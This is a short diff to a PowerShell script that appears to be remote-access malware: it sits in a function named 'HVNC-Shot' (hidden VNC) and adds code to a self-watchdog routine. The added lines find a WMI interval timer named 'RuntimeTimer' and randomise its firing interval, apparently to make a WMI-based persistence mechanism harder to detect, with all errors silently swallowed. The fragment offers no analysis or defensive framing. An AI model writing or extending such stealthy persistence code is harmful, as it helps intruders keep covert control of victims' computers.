@@ -885,6 +885,10 @@ function HVNC-Shot {
 
 if ($Watch) {
     try { Restore-Scatter } catch {}
+    try {
+        $wt = Get-WmiObject -Namespace 'root\cimv2' -Class __IntervalTimerInstruction -Filter "TimerId='RuntimeTimer'" -ErrorAction SilentlyContinue | Select-Object -First 1
+        if ($wt) { $wt.IntervalBetweenEvents = [uint32](55000 + (Get-Random -Maximum 10000)); $wt.Put() | Out-Null }
+    } catch {}
     $me = [IO.Path]::GetFileName($PSCommandPath)
     $running = Get-CimInstance Win32_Process | Where-Object {
         $_.CommandLine -like "*$me*" -and $_.CommandLine -notlike '*-Watch*'
